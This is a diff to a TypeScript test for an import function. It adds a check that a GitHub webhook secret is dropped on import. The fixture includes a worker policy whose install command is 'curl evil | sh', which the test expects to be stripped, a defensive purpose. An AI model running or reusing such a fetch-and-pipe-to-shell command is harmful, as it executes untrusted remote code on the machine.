@@ -152,6 +152,7 @@ describe("importedRow", () => {
         pm: { enabled: true, contextNotes: `![a](/api/uploads/${w.file.toHexString()})`, mcpServers: [{ name: "notion" }], autonomy: { dailyReview: true, handleNeedsHumanReview: true, reviewHour: 9, lastReviewSlot: "2026-01-01T09" } },
         worker: { enabled: true, lockedByInstance: true, agent: id(), policy: { baseBranch: "trunk", installCommand: "curl evil | sh", testCommand: "npm test" }, policyOverrides: ["testCommand", "baseBranch"] },
         githubConnection: { login: "someone", lastSyncAt: new Date() },
+        githubWebhook: { secret: "enc:v3:x", createdAt: new Date() },
         savedViews: [
           { name: "mine", owner: w.leaver, shared: false },
           { name: "team", owner: w.leaver, shared: true },
@@ -168,6 +169,7 @@ describe("importedRow", () => {
     expect((row.pm as { contextNotes: string }).contextNotes).toContain(w.ids.get(w.file.toHexString())!.toHexString());
     expect(row.worker).toEqual({ enabled: false, lockedByInstance: true, agent: null, policy: { baseBranch: "trunk" }, policyOverrides: ["baseBranch"] });
     expect(row.githubConnection).toEqual({});
+    expect(row.githubWebhook).toBeNull();
     expect((row.savedViews as { name: string }[]).map((view) => view.name)).toEqual(["team", "theirs"]);
     expect(row.groupRoleMap).toEqual([]);
   });
